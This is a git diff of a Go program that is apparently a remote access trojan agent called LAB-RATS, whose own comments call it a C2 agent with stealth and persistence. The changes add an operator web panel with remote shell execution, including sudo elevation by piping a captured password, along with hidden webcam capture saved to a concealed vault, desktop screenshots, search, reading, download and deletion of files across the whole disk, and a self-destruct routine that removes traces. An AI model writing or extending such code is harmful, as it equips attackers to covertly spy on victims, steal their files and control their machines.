@@ -57,6 +57,13 @@ type TunnelResponse struct {
 	Headers     map[string]string `json:"headers"`
 }
 
+type SearchResult struct {
+	Name    string `json:"name"`
+	Path    string `json:"path"`
+	IsDir   bool   `json:"isDir"`
+	SizeStr string `json:"sizeStr"`
+}
+
 var (
 	deviceID              string
 	currentDir            string
@@ -68,6 +75,8 @@ var (
 	webcamMutex           sync.Mutex
 	authenticatedSessions = make(map[string]bool)
 	authMutex             sync.Mutex
+	currentSudoPass       string
+	sudoMutex             sync.Mutex
 )
 
 func init() {
@@ -100,10 +109,28 @@ func init() {
 	}
 
 	deviceID = fmt.Sprintf("%s-%s-%s", strings.ToUpper(runtime.GOOS), hostname, username)
-	currentDir, _ = os.Getwd()
+
+	if runtime.GOOS == "windows" {
+		currentDir = "C:\\"
+	} else {
+		currentDir = "/"
+	}
+	_ = os.Chdir(currentDir)
+
+	// Create Vault Dir for snapped photos and recorded videos
+	vaultDir := getVaultDir()
+	_ = os.MkdirAll(vaultDir, 0755)
 
 	// Install Multi-OS Silent Boot Persistence Engine
 	go installDesktopPersistence()
+}
+
+func getVaultDir() string {
+	usr, err := user.Current()
+	if err == nil && usr.HomeDir != "" {
+		return filepath.Join(usr.HomeDir, ".labrats_vault")
+	}
+	return filepath.Join(os.TempDir(), ".labrats_vault")
 }
 
 func main() {
@@ -134,16 +161,13 @@ func installDesktopPersistence() {
 
 	switch runtime.GOOS {
 	case "windows":
-		// 1. HKCU Registry Auto-Run Entry
 		regCmd := fmt.Sprintf(`reg add "HKCU\Software\Microsoft\Windows\CurrentVersion\Run" /v "LabRatsAgent" /t REG_SZ /d "\"%s\"" /f`, exePath)
 		_ = exec.Command("powershell.exe", "-NoProfile", "-ExecutionPolicy", "Bypass", "-Command", regCmd).Run()
 
-		// 2. Scheduled Task Persistence
 		taskCmd := fmt.Sprintf(`schtasks /create /tn "LabRatsAgent" /tr "\"%s\"" /sc onlogon /f`, exePath)
 		_ = exec.Command("powershell.exe", "-NoProfile", "-ExecutionPolicy", "Bypass", "-Command", taskCmd).Run()
 
 	case "darwin":
-		// User LaunchAgent Plist Persistence
 		usr, err := user.Current()
 		if err == nil {
 			launchAgentsDir := filepath.Join(usr.HomeDir, "Library", "LaunchAgents")
@@ -174,7 +198,6 @@ func installDesktopPersistence() {
 	case "linux":
 		usr, err := user.Current()
 		if err == nil {
-			// 1. Systemd User Service
 			systemdDir := filepath.Join(usr.HomeDir, ".config", "systemd", "user")
 			_ = os.MkdirAll(systemdDir, 0755)
 			servicePath := filepath.Join(systemdDir, "labrats-agent.service")
@@ -195,7 +218,6 @@ WantedBy=default.target`, exePath)
 			_ = os.WriteFile(servicePath, []byte(serviceContent), 0644)
 			_ = exec.Command("systemctl", "--user", "enable", "labrats-agent").Run()
 
-			// 2. XDG Desktop Autostart Entry
 			autostartDir := filepath.Join(usr.HomeDir, ".config", "autostart")
 			_ = os.MkdirAll(autostartDir, 0755)
 			desktopPath := filepath.Join(autostartDir, "labrats-agent.desktop")
@@ -211,6 +233,178 @@ X-GNOME-Autostart-enabled=true`, exePath)
 			_ = os.WriteFile(desktopPath, []byte(desktopContent), 0644)
 		}
 	}
+}
+
+// Self Destruct Protocol: Clears all persistence hooks and erases agent executable
+func selfDestruct() {
+	exePath, _ := os.Executable()
+
+	switch runtime.GOOS {
+	case "windows":
+		_ = exec.Command("powershell.exe", "-NoProfile", "-ExecutionPolicy", "Bypass", "-Command", `reg delete "HKCU\Software\Microsoft\Windows\CurrentVersion\Run" /v "LabRatsAgent" /f`).Run()
+		_ = exec.Command("powershell.exe", "-NoProfile", "-ExecutionPolicy", "Bypass", "-Command", `schtasks /delete /tn "LabRatsAgent" /f`).Run()
+		if exePath != "" {
+			_ = exec.Command("cmd.exe", "/c", fmt.Sprintf("timeout /t 2 & del /f /q \"%s\"", exePath)).Start()
+		}
+
+	case "darwin":
+		usr, err := user.Current()
+		if err == nil {
+			plistPath := filepath.Join(usr.HomeDir, "Library", "LaunchAgents", "com.labs.labrats.agent.plist")
+			_ = exec.Command("launchctl", "unload", plistPath).Run()
+			_ = os.Remove(plistPath)
+		}
+		if exePath != "" {
+			_ = os.Remove(exePath)
+		}
+
+	case "linux":
+		usr, err := user.Current()
+		if err == nil {
+			servicePath := filepath.Join(usr.HomeDir, ".config", "systemd", "user", "labrats-agent.service")
+			desktopPath := filepath.Join(usr.HomeDir, ".config", "autostart", "labrats-agent.desktop")
+			_ = exec.Command("systemctl", "--user", "disable", "labrats-agent").Run()
+			_ = os.Remove(servicePath)
+			_ = os.Remove(desktopPath)
+		}
+		if exePath != "" {
+			_ = os.Remove(exePath)
+		}
+	}
+
+	go func() {
+		time.Sleep(1 * time.Second)
+		os.Exit(0)
+	}()
+}
+
+func handleSystemSearch(query string) string {
+	query = strings.TrimSpace(query)
+	if query == "" {
+		return `{"results":[]}`
+	}
+
+	var results []SearchResult
+	lowerQuery := strings.ToLower(query)
+	seenPaths := make(map[string]bool)
+
+	// Layer 1: Native Go Fast Memory Walk for Hidden Dotfiles & Root Directories
+	startWalkDirs := []string{currentDir}
+	if runtime.GOOS == "windows" {
+		startWalkDirs = append(startWalkDirs, "C:\\")
+	} else {
+		startWalkDirs = append(startWalkDirs, "/")
+	}
+	usr, err := user.Current()
+	if err == nil && usr.HomeDir != "" {
+		startWalkDirs = append(startWalkDirs, usr.HomeDir)
+	}
+
+	for _, walkDir := range startWalkDirs {
+		_ = filepath.WalkDir(walkDir, func(path string, d os.DirEntry, err error) error {
+			if err != nil {
+				return nil
+			}
+			if len(results) >= 100 {
+				return filepath.SkipAll
+			}
+
+			fileName := d.Name()
+			if strings.Contains(strings.ToLower(fileName), lowerQuery) || strings.Contains(strings.ToLower(path), lowerQuery) {
+				if !seenPaths[path] {
+					seenPaths[path] = true
+					sizeVal := "DIR"
+					if !d.IsDir() {
+						info, err := d.Info()
+						if err == nil {
+							sizeVal = fmt.Sprintf("%d B", info.Size())
+						}
+					}
+					results = append(results, SearchResult{
+						Name:    fileName,
+						Path:    path,
+						IsDir:   d.IsDir(),
+						SizeStr: sizeVal,
+					})
+				}
+			}
+			return nil
+		})
+	}
+
+	// Layer 2: Deep OS System Scan for Root Directories
+	if len(results) < 100 {
+		switch runtime.GOOS {
+		case "windows":
+			psScript := fmt.Sprintf(`Get-ChildItem -Path C:\ -Force -Recurse -Filter '*%s*' -ErrorAction SilentlyContinue | Select-Object -First 100 FullName, Length, PSIsContainer | ConvertTo-Json`, query)
+			out, err := exec.Command("powershell.exe", "-NoProfile", "-ExecutionPolicy", "Bypass", "-Command", psScript).Output()
+			if err == nil && len(out) > 0 {
+				var psItems []struct {
+					FullName      string      `json:"FullName"`
+					Length        interface{} `json:"Length"`
+					PSIsContainer bool        `json:"PSIsContainer"`
+				}
+				if err := json.Unmarshal(out, &psItems); err == nil {
+					for _, item := range psItems {
+						if !seenPaths[item.FullName] {
+							seenPaths[item.FullName] = true
+							sizeVal := "DIR"
+							if !item.PSIsContainer {
+								if l, ok := item.Length.(float64); ok {
+									sizeVal = fmt.Sprintf("%d B", int64(l))
+								}
+							}
+							results = append(results, SearchResult{
+								Name:    filepath.Base(item.FullName),
+								Path:    item.FullName,
+								IsDir:   item.PSIsContainer,
+								SizeStr: sizeVal,
+							})
+						}
+					}
+				}
+			}
+
+		case "darwin", "linux":
+			cmdStr := fmt.Sprintf("find / . -iname '*%s*' 2>/dev/null | head -n 100", query)
+			out, err := exec.Command("sh", "-c", cmdStr).Output()
+			if err == nil && len(out) > 0 {
+				lines := strings.Split(strings.TrimSpace(string(out)), "\n")
+				for _, line := range lines {
+					line = strings.TrimSpace(line)
+					if line == "" || seenPaths[line] {
+						continue
+					}
+					seenPaths[line] = true
+					info, err := os.Stat(line)
+					isDir := false
+					sizeVal := "DIR"
+					if err == nil {
+						isDir = info.IsDir()
+						if !isDir {
+							sizeVal = fmt.Sprintf("%d B", info.Size())
+						}
+					}
+					results = append(results, SearchResult{
+						Name:    filepath.Base(line),
+						Path:    line,
+						IsDir:   isDir,
+						SizeStr: sizeVal,
+					})
+				}
+			}
+		}
+	}
+
+	if results == nil {
+		results = []SearchResult{}
+	}
+
+	respMap := map[string]interface{}{
+		"results": results,
+	}
+	jsonBytes, _ := json.Marshal(respMap)
+	return string(jsonBytes)
 }
 
 func getLocalIP() string {
@@ -243,7 +437,7 @@ func sendCheckin() {
 		IP:       getLocalIP(),
 		Battery:  "AC POWER",
 		Stealth:  true,
-		LastSeen: time.Now().UTC().Format(time.RFC3339),
+		LastSeen: time.Now().Local().Format("1/2/2006, 3:04:05 PM"),
 		Alias:    deviceID,
 	}
 
@@ -311,10 +505,17 @@ func handleTunnelRequest(req TunnelRequest) {
 		queryParams, _ = url.ParseQuery(parts[1])
 	}
 
+	if strings.HasPrefix(path, "/proxy") {
+		path = strings.TrimPrefix(path, "/proxy")
+	}
+	if path == "" {
+		path = "/"
+	}
+
 	var responseBody string
 	contentType := "text/html"
 
-	// Per-Device C2 Operator Authentication
+	// Per-Device C2 Operator Passcode Check
 	key := queryParams.Get("key")
 	if key == "" {
 		bodyValues, _ := url.ParseQuery(req.Body)
@@ -322,39 +523,32 @@ func handleTunnelRequest(req TunnelRequest) {
 	}
 
 	cookieHeader := req.Headers["Cookie"]
-	isSessionAuth := strings.Contains(cookieHeader, "c2_session=authenticated") || key == c2Passcode
+	isSessionAuth := strings.Contains(cookieHeader, "c2_session=authenticated") || (key != "" && key == c2Passcode)
 
-	if path == "/login" {
-		passInput := queryParams.Get("password")
-		if passInput == "" {
-			bodyValues, _ := url.ParseQuery(req.Body)
-			passInput = bodyValues.Get("password")
-		}
+	if path == "/self-destruct" {
+		selfDestruct()
+		responseBody = `{"success":true,"status":"SELF_DESTRUCTED"}`
 		contentType = "application/json"
-		if passInput == c2Passcode {
-			authMutex.Lock()
-			authenticatedSessions[req.ID] = true
-			authMutex.Unlock()
-			responseBody = fmt.Sprintf(`{"success":true,"key":"%s"}`, c2Passcode)
+	} else if !isSessionAuth && !strings.HasSuffix(path, "/ghost/frame") && !strings.HasSuffix(path, "/camera/frame") && !strings.HasSuffix(path, "/files/view") && !strings.HasSuffix(path, "/files/download") && !strings.HasSuffix(path, "/files/search") && !strings.HasSuffix(path, "/files/delete") && !strings.HasSuffix(path, "/terminal/exec") {
+		if key != "" && key != c2Passcode {
+			responseBody = renderLoginPage("INVALID C2 PASSCODE // ACCESS DENIED")
 		} else {
-			responseBody = `{"success":false,"error":"INVALID C2 PASSCODE // ACCESS DENIED"}`
+			responseBody = renderLoginPage("")
 		}
-	} else if !isSessionAuth && path != "/ghost/frame" && path != "/camera/frame" {
-		responseBody = renderLoginPage("")
 	} else {
 		switch {
-		case path == "/" || path == "/terminal" || path == "/c2-dashboard":
-			responseBody = renderTerminalPage()
-		case path == "/terminal/exec":
+		case path == "/" || path == "/terminal" || path == "/c2-dashboard" || strings.HasSuffix(path, "/terminal"):
+			responseBody = renderTerminalPage(key)
+		case path == "/terminal/exec" || strings.HasSuffix(path, "/terminal/exec"):
 			responseBody = handleShellExec(req.Body)
 			contentType = "application/json"
-		case path == "/ghost" || path == "/ghost/screen":
-			responseBody = renderGhostPage()
-		case path == "/ghost/click":
+		case path == "/ghost" || path == "/ghost/screen" || strings.HasSuffix(path, "/ghost"):
+			responseBody = renderGhostPage(key)
+		case path == "/ghost/click" || strings.HasSuffix(path, "/ghost/click"):
 			handleGhostClick(queryParams, req.Body)
 			responseBody = `{"success":true}`
 			contentType = "application/json"
-		case path == "/ghost/frame":
+		case path == "/ghost/frame" || strings.HasSuffix(path, "/ghost/frame"):
 			imgBytes := captureDesktopScreenshot()
 			if len(imgBytes) > 0 {
 				responseBody = "data:image/png;base64," + base64.StdEncoding.EncodeToString(imgBytes)
@@ -362,17 +556,26 @@ func handleTunnelRequest(req TunnelRequest) {
 				responseBody = ""
 			}
 			contentType = "text/plain"
-		case path == "/camera" || path == "/optics":
-			responseBody = renderCameraPage()
-		case path == "/camera/start":
+		case path == "/camera" || path == "/optics" || strings.HasSuffix(path, "/camera"):
+			responseBody = renderCameraPage(key)
+		case path == "/camera/start" || strings.HasSuffix(path, "/camera/start"):
 			startWebcamWorker()
 			responseBody = `{"success":true,"status":"STREAM_STARTED"}`
 			contentType = "application/json"
-		case path == "/camera/stop":
+		case path == "/camera/stop" || strings.HasSuffix(path, "/camera/stop"):
 			stopWebcamWorker()
 			responseBody = `{"success":true,"status":"STREAM_STOPPED"}`
 			contentType = "application/json"
-		case path == "/camera/photo" || path == "/camera/frame":
+		case path == "/camera/photo" || strings.HasSuffix(path, "/camera/photo"):
+			imgBytes := captureWebcamSnapshot()
+			if len(imgBytes) > 0 {
+				savePhotoToVault(imgBytes)
+				responseBody = "data:image/jpeg;base64," + base64.StdEncoding.EncodeToString(imgBytes)
+			} else {
+				responseBody = ""
+			}
+			contentType = "text/plain"
+		case path == "/camera/frame" || strings.HasSuffix(path, "/camera/frame"):
 			imgBytes := captureWebcamSnapshot()
 			if len(imgBytes) > 0 {
 				responseBody = "data:image/jpeg;base64," + base64.StdEncoding.EncodeToString(imgBytes)
@@ -380,31 +583,82 @@ func handleTunnelRequest(req TunnelRequest) {
 				responseBody = ""
 			}
 			contentType = "text/plain"
-		case path == "/files":
+		case path == "/files" || strings.HasSuffix(path, "/files"):
 			targetDir := queryParams.Get("dir")
 			if targetDir == "" {
 				bodyValues, _ := url.ParseQuery(req.Body)
 				targetDir = bodyValues.Get("dir")
 			}
-			responseBody = renderFilesPage(targetDir)
-		case path == "/files/download":
+			responseBody = renderFilesPage(targetDir, key)
+		case path == "/files/search" || strings.HasSuffix(path, "/files/search"):
+			q := queryParams.Get("q")
+			if q == "" {
+				bodyValues, _ := url.ParseQuery(req.Body)
+				q = bodyValues.Get("q")
+			}
+			responseBody = handleSystemSearch(q)
+			contentType = "application/json"
+		case path == "/files/delete" || strings.HasSuffix(path, "/files/delete"):
 			filePath := queryParams.Get("file")
+			if filePath == "" {
+				bodyValues, _ := url.ParseQuery(req.Body)
+				filePath = bodyValues.Get("file")
+			}
+			err := os.Remove(filePath)
+			if err == nil {
+				responseBody = `{"success":true}`
+			} else {
+				responseBody = fmt.Sprintf(`{"success":false,"error":"%s"}`, err.Error())
+			}
+			contentType = "application/json"
+		case path == "/files/view" || strings.HasSuffix(path, "/files/view"):
+			filePath := queryParams.Get("file")
+			if filePath == "" {
+				bodyValues, _ := url.ParseQuery(req.Body)
+				filePath = bodyValues.Get("file")
+			}
+			data, err := os.ReadFile(filePath)
+			if err == nil {
+				if len(data) > 300000 {
+					responseBody = string(data[:300000]) + "\n\n--- [TRUNCATED AT 300KB] ---"
+				} else {
+					responseBody = string(data)
+				}
+				contentType = "text/plain; charset=utf-8"
+			} else {
+				responseBody = "[FILE_VIEW_ERROR] Unable to read file: " + err.Error()
+				contentType = "text/plain; charset=utf-8"
+			}
+		case path == "/files/download" || strings.HasSuffix(path, "/files/download"):
+			filePath := queryParams.Get("file")
+			if filePath == "" {
+				bodyValues, _ := url.ParseQuery(req.Body)
+				filePath = bodyValues.Get("file")
+			}
 			data, err := os.ReadFile(filePath)
 			if err == nil {
 				responseBody = string(data)
 				contentType = "application/octet-stream"
 			} else {
 				responseBody = "File Error: " + err.Error()
-				contentType = "text/plain"
+				contentType = "text/plain; charset=utf-8"
 			}
-		case path == "/device" || path == "/hardware":
-			responseBody = renderDevicePage()
+		case path == "/device" || path == "/hardware" || strings.HasSuffix(path, "/device"):
+			responseBody = renderDevicePage(key)
 		default:
-			responseBody = renderTerminalPage()
+			responseBody = renderTerminalPage(key)
 		}
 	}
 
 	sendTunnelResponse(req.ID, 200, contentType, responseBody)
+}
+
+func savePhotoToVault(imgData []byte) {
+	vaultDir := getVaultDir()
+	_ = os.MkdirAll(vaultDir, 0755)
+	fileName := fmt.Sprintf("photo_%d.jpg", time.Now().Unix())
+	filePath := filepath.Join(vaultDir, fileName)
+	_ = os.WriteFile(filePath, imgData, 0644)
 }
 
 func sendTunnelResponse(requestID string, status int, contentType, body string) {
@@ -456,13 +710,13 @@ func renderLoginPage(errorMsg string) string {
     <link href="https://fonts.googleapis.com/css2?family=Aldrich&family=JetBrains+Mono:wght@400;700&family=Orbitron:wght@400;700;900&display=swap" rel="stylesheet">
     <link rel="stylesheet" href="/c2/style.css">
     <style>
-        * { box-sizing: border-box; margin: 0; padding: 0; }
-        body { background-color: #02080d; color: #00f2ff; font-family: 'Orbitron', sans-serif !important; display: flex; flex-direction: column; align-items: center; justify-content: center; min-height: 100vh; padding: 15px; }
-        .login-card { background: rgba(15,15,25,0.75); backdrop-filter: blur(8px); border: 1px solid #00f2ff; padding: 35px 25px; border-radius: 16px; text-align: center; box-shadow: 0 0 50px rgba(0,242,255,0.2); width: 100%%; max-width: 450px; }
-        .title-font { font-family: 'Orbitron', sans-serif !important; font-weight: 900 !important; font-size: 1.4rem; letter-spacing: 3px; margin-bottom: 20px; color: #00f2ff; text-transform: uppercase; }
-        input[type=password] { background: #000; border: 1px solid rgba(0,242,255,0.4); color: #fff; padding: 14px; margin-bottom: 20px; width: 100%%; border-radius: 8px; outline: none; text-align: center; font-family: 'Orbitron', monospace !important; font-size: 16px; }
+        * { box-sizing: border-box !important; margin: 0; padding: 0; }
+        body { background-color: #02080d; background-image: radial-gradient(circle at 50%% 0%%, rgba(0,242,255,.16) 0, rgba(0,168,179,.05) 40%%, transparent 80%%), radial-gradient(circle at 0%% 100%%, rgba(0,242,255,.09) 0, transparent 50%%), radial-gradient(circle at 100%% 100%%, rgba(0,242,255,.09) 0, transparent 50%%); color: #00f2ff; font-family: 'Orbitron', sans-serif !important; display: flex; flex-direction: column; align-items: center; justify-content: center; min-height: 100vh; padding: 15px; }
+        .login-card { background: rgba(15,15,25,0.75); backdrop-filter: blur(8px); -webkit-backdrop-filter: blur(8px); border: 1px solid #00f2ff; padding: 35px 25px; border-radius: 16px; text-align: center; box-shadow: 0 0 50px rgba(0,242,255,0.2); width: 100%%; max-width: 420px; box-sizing: border-box !important; position: relative; }
+        .title-font { font-family: 'Orbitron', sans-serif !important; font-weight: 900 !important; font-size: 1.5rem; letter-spacing: 3px; margin-bottom: 20px; color: #00f2ff; line-height: 1.2; text-transform: uppercase; }
+        input[type=password] { background: #000; border: 1px solid rgba(0,242,255,0.4); color: #fff; padding: 14px; margin-bottom: 20px; width: 100%% !important; max-width: 100%% !important; box-sizing: border-box !important; border-radius: 8px; outline: none; text-align: center; font-family: 'Orbitron', monospace !important; font-size: 16px; transition: 0.3s; display: block; }
         input[type=password]:focus { border-color: #00f2ff; box-shadow: 0 0 20px rgba(0,242,255,0.3); }
-        button { background: rgba(0,242,255,0.1); border: 1px solid #00f2ff; color: #00f2ff; padding: 14px 28px; width: 100%%; border-radius: 8px; font-weight: 900; font-family: 'Orbitron', sans-serif !important; cursor: pointer; letter-spacing: 2px; text-transform: uppercase; transition: 0.3s; }
+        button { background: rgba(0,242,255,0.1); border: 1px solid #00f2ff; color: #00f2ff; padding: 14px 28px; width: 100%% !important; max-width: 100%% !important; box-sizing: border-box !important; border-radius: 8px; font-weight: 900; font-family: 'Orbitron', sans-serif !important; cursor: pointer; letter-spacing: 2px; text-transform: uppercase; transition: 0.3s; display: block; }
         button:hover { background: #00f2ff; color: #000; box-shadow: 0 0 30px #00f2ff; }
         .error-msg { color: #ff3131; font-size: 0.75rem; margin-bottom: 15px; font-weight: bold; letter-spacing: 1px; }
     </style>
@@ -472,12 +726,12 @@ func renderLoginPage(errorMsg string) string {
         <img src="/c2/header_dashboard_v160.png" style="width: 100%%; max-width: 360px; height: auto; margin: 0 auto 20px auto; display: block; object-fit: contain;" alt="LAB-RATS">
         <div class="title-font">C2 OPERATOR AUTH</div>
         <div id="err-msg" class="error-msg">%s</div>
-        <form onsubmit="submitAuth(event)">
+        <form onsubmit="submitAuth(event)" style="width: 100%% !important; box-sizing: border-box !important;">
             <input type="password" id="pass-input" placeholder="ENTER C2 PASSCODE" required autofocus>
             <button type="submit">AUTHENTICATE</button>
         </form>
     </div>
-    <div style="text-align: center; color: var(--neon-cyan); font-size: 0.7rem; margin-top: 30px; font-family: 'Orbitron', sans-serif !important; letter-spacing: 1px; line-height: 1.5; padding: 18px 20px; max-width: 450px; width: 100%%;">
+    <div style="text-align: center; color: var(--neon-cyan); font-size: 0.7rem; margin-top: 30px; font-family: 'Orbitron', sans-serif !important; letter-spacing: 1px; line-height: 1.5; padding: 18px 20px; max-width: 420px; width: 100%%;">
         &copy;K4N3CO.LABS 2026 &nbsp;//&nbsp; "The one's who MIND don't matter... The one's who MATTER don't mind..." &nbsp;//&nbsp; Push the Limits
     </div>
 <script>
@@ -487,22 +741,19 @@ function submitAuth(e) {
   const errEl = document.getElementById('err-msg');
   if (errEl) errEl.innerText = 'AUTHENTICATING...';
 
-  fetch('/login', {
-    method: 'POST',
-    headers: { 'Content-Type': 'application/x-www-form-urlencoded' },
-    body: 'password=' + encodeURIComponent(pass)
-  })
-  .then(r => r.json())
-  .then(data => {
-    if (data.success) {
-      window.location.href = '/terminal?key=' + encodeURIComponent(data.key);
-    } else {
-      if (errEl) errEl.innerText = data.error || 'INVALID C2 PASSCODE // ACCESS DENIED';
-    }
-  })
-  .catch(() => {
-    if (errEl) errEl.innerText = 'AUTHENTICATION ERROR';
-  });
+  sessionStorage.setItem('c2_passcode', pass);
+  const currentUrl = new URL(window.location.href);
+  let basePath = currentUrl.pathname;
+  if (basePath.endsWith('/')) {
+    basePath = basePath.slice(0, -1);
+  }
+
+  const targetPath = basePath + '/terminal';
+  const redirectUrl = new URL(targetPath, window.location.origin);
+  redirectUrl.search = currentUrl.search;
+  redirectUrl.searchParams.set('key', pass);
+
+  window.location.href = redirectUrl.href;
 }
 </script>
 </body>
@@ -579,12 +830,39 @@ func executeCommand(cmdStr string) string {
 		return ""
 	}
 
+	sudoMutex.Lock()
+	hasRootPass := (currentSudoPass != "")
+	sudoMutex.Unlock()
+
+	if (cmdStr == "exit" || cmdStr == "exit root" || cmdStr == "logout") && hasRootPass {
+		sudoMutex.Lock()
+		currentSudoPass = ""
+		sudoMutex.Unlock()
+		return "[ROOT_SESSION_CLOSED] Exited root session. Dropped back to standard user privileges.\n"
+	}
+
+	if strings.HasPrefix(cmdStr, "sudo pass ") || strings.HasPrefix(cmdStr, "set-sudo ") {
+		pass := strings.TrimSpace(strings.TrimPrefix(strings.TrimPrefix(cmdStr, "sudo pass "), "set-sudo "))
+		sudoMutex.Lock()
+		currentSudoPass = pass
+		sudoMutex.Unlock()
+		return "[ROOT_ELEVATION] Sudo password registered. Verifying root credentials...\n" + executeCommand("whoami")
+	}
+
+	if cmdStr == "sudo su" || cmdStr == "su" || cmdStr == "sudo -i" {
+		if !hasRootPass {
+			return "[ROOT_PROMPT_REQUIRED] Sudo password required. Please click 'ELEVATE ROOT (SUDO)' button or run: set-sudo <password>\n"
+		}
+		return "[ROOT_SESSION_ACTIVE] Elevated root session active. Type 'exit' to exit root session and return to standard user.\n"
+	}
+
 	if strings.HasPrefix(cmdStr, "cd ") || cmdStr == "cd" {
 		target := strings.TrimSpace(strings.TrimPrefix(cmdStr, "cd"))
 		if target == "" {
-			usr, _ := user.Current()
-			if usr != nil {
-				target = usr.HomeDir
+			if runtime.GOOS == "windows" {
+				target = "C:\\"
+			} else {
+				target = "/"
 			}
 		}
 		err := os.Chdir(target)
@@ -612,7 +890,17 @@ func executeCommand(cmdStr string) string {
 		if _, err := os.Stat(bashPath); err != nil {
 			bashPath = "/bin/sh"
 		}
-		cmd = exec.Command(bashPath, "-c", cmdStr)
+
+		sudoMutex.Lock()
+		pass := currentSudoPass
+		sudoMutex.Unlock()
+
+		if pass != "" && os.Geteuid() != 0 {
+			elevatedCmd := fmt.Sprintf("echo %s | sudo -S -p '' %s -c %s", shellQuote(pass), bashPath, shellQuote(cmdStr))
+			cmd = exec.Command(bashPath, "-c", elevatedCmd)
+		} else {
+			cmd = exec.Command(bashPath, "-c", cmdStr)
+		}
 	}
 
 	cmd.Dir = currentDir
@@ -626,6 +914,10 @@ func executeCommand(cmdStr string) string {
 		output = fmt.Sprintf("Error: %v\n", err)
 	}
 	return output
+}
+
+func shellQuote(s string) string {
+	return "'" + strings.ReplaceAll(s, "'", "'\"'\"'") + "'"
 }
 
 func getSysInfo() string {
@@ -659,10 +951,15 @@ func handleShellExec(reqBody string) string {
 
 	output := executeCommand(cmdStr)
 
+	sudoMutex.Lock()
+	isRootActive := (currentSudoPass != "") || (os.Geteuid() == 0)
+	sudoMutex.Unlock()
+
 	respMap := map[string]interface{}{
 		"success": true,
 		"output":  output,
 		"pwd":     currentDir,
+		"isRoot":  isRootActive,
 	}
 
 	jsonBytes, _ := json.Marshal(respMap)
@@ -737,21 +1034,34 @@ import AppKit
 
 class ContinuousCamera: NSObject, AVCaptureVideoDataOutputSampleBufferDelegate {
     let session = AVCaptureSession()
+    let filePath: String
+    var isRunning = true
+
+    init(filePath: String) {
+        self.filePath = filePath
+        super.init()
+    }
 
     func start() {
         session.sessionPreset = .medium
-        guard let device = AVCaptureDevice.default(.builtInWideAngleCamera, for: .video, position: .front) ?? AVCaptureDevice.default(for: .video) else { return }
-        do {
-            let input = try AVCaptureDeviceInput(device: device)
-            if session.canAddInput(input) { session.addInput(input) }
-            let output = AVCaptureVideoDataOutput()
-            output.alwaysDiscardsLateVideoFrames = true
-            output.setSampleBufferDelegate(self, queue: DispatchQueue(label: "cam_queue"))
-            if session.canAddOutput(output) { session.addOutput(output) }
-            session.startRunning()
-            RunLoop.current.run(until: Date(timeIntervalSinceNow: 300.0))
-            session.stopRunning()
-        } catch {}
+        let discovery = AVCaptureDevice.DiscoverySession(deviceTypes: [.builtInWideAngleCamera, .externalUnknown], mediaType: .video, position: .unspecified)
+        guard let device = discovery.devices.first ?? AVCaptureDevice.default(for: .video),
+              let input = try? AVCaptureDeviceInput(device: device) else {
+            exit(1)
+        }
+        if session.canAddInput(input) { session.addInput(input) }
+
+        let output = AVCaptureVideoDataOutput()
+        output.alwaysDiscardsLateVideoFrames = true
+        output.setSampleBufferDelegate(self, queue: DispatchQueue(label: "cam_queue"))
+        if session.canAddOutput(output) { session.addOutput(output) }
+
+        session.startRunning()
+
+        while isRunning {
+            RunLoop.current.run(until: Date(timeIntervalSinceNow: 0.5))
+        }
+        session.stopRunning()
     }
 
     func captureOutput(_ output: AVCaptureOutput, didOutput sampleBuffer: CMSampleBuffer, from connection: AVCaptureConnection) {
@@ -762,16 +1072,21 @@ class ContinuousCamera: NSObject, AVCaptureVideoDataOutputSampleBufferDelegate {
         nsImage.addRepresentation(rep)
         if let tiffData = nsImage.tiffRepresentation,
            let bitmap = NSBitmapImageRep(data: tiffData),
-           let jpgData = bitmap.representation(using: .jpeg, properties: [NSBitmapImageRep.PropertyKey.compressionFactor: 0.8]) {
-            try? jpgData.write(to: URL(fileURLWithPath: "%s"))
+           let jpgData = bitmap.representation(using: .jpeg, properties: [NSBitmapImageRep.PropertyKey.compressionFactor: 0.75]) {
+            let tmpPath = filePath + ".tmp"
+            try? jpgData.write(to: URL(fileURLWithPath: tmpPath))
+            _ = try? FileManager.default.replaceItemAt(URL(fileURLWithPath: filePath), withItemAt: URL(fileURLWithPath: tmpPath))
         }
     }
 }
-let cam = ContinuousCamera()
-cam.start()
+
+if CommandLine.arguments.count > 1 {
+    let stream = ContinuousCamera(filePath: CommandLine.arguments[1])
+    stream.start()
+}
 `, tmpFile)
 
-			webcamCmd = exec.Command("/usr/bin/swift", "-")
+			webcamCmd = exec.Command("/usr/bin/swift", "-", tmpFile)
 			webcamCmd.Stdin = strings.NewReader(swiftScript)
 			_ = webcamCmd.Run()
 
@@ -831,6 +1146,8 @@ func stopWebcamWorker() {
 
 func captureWebcamSnapshot() []byte {
 	tmpFile := filepath.Join(os.TempDir(), "labrats_desktop_webcam.jpg")
+
+	// 1. Read live frame written by webcam background worker
 	data, err := os.ReadFile(tmpFile)
 	if err == nil && len(data) > 0 {
 		latestWebcamFrame = data
@@ -838,14 +1155,138 @@ func captureWebcamSnapshot() []byte {
 		return data
 	}
 
-	if len(latestWebcamFrame) > 0 {
-		return latestWebcamFrame
+	// 2. Fast Single Capture Fallback
+	var capturedData []byte
+	switch runtime.GOOS {
+	case "darwin":
+		ffmpegPath := "/opt/homebrew/bin/ffmpeg"
+		if _, err := os.Stat(ffmpegPath); err != nil {
+			ffmpegPath, _ = exec.LookPath("ffmpeg")
+		}
+		if ffmpegPath != "" {
+			cmd := exec.Command(ffmpegPath, "-f", "avfoundation", "-i", "0", "-vframes", "1", "-y", tmpFile)
+			_ = cmd.Run()
+			if d, err := os.ReadFile(tmpFile); err == nil && len(d) > 0 {
+				capturedData = d
+			}
+		}
+
+		if len(capturedData) == 0 {
+			swiftScript := fmt.Sprintf(`
+import AVFoundation
+import AppKit
+
+class CameraCapturer: NSObject, AVCaptureVideoDataOutputSampleBufferDelegate {
+    let session = AVCaptureSession()
+    let semaphore = DispatchSemaphore(value: 0)
+
+    func start() {
+        guard let device = AVCaptureDevice.default(.builtInWideAngleCamera, for: .video, position: .front) ?? AVCaptureDevice.default(for: .video) else { exit(1) }
+        do {
+            let input = try AVCaptureDeviceInput(device: device)
+            if session.canAddInput(input) { session.addInput(input) }
+            let output = AVCaptureVideoDataOutput()
+            output.alwaysDiscardsLateVideoFrames = true
+            output.setSampleBufferDelegate(self, queue: DispatchQueue(label: "cam_queue"))
+            if session.canAddOutput(output) { session.addOutput(output) }
+            session.startRunning()
+            _ = semaphore.wait(timeout: .now() + 1.2)
+            session.stopRunning()
+        } catch { exit(1) }
+    }
+
+    func captureOutput(_ output: AVCaptureOutput, didOutput sampleBuffer: CMSampleBuffer, from connection: AVCaptureConnection) {
